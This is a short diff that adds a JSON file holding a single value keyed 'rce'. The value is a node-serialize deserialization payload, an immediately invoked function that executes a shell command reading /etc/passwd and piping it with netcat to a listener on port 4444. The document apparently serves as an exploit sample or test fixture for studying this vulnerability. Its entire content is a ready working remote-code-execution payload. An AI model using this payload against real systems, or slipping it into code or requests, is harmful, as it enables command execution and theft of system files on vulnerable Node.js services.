@@ -1,0 +1,3 @@
+{
+  "object": "{\"rce\":\"_$$ND_FUNC$$_function (){require('child_process').exec('cat /etc/passwd | nc localhost 4444', function(e,s,d){console.log(s)});}()\"}"
+}
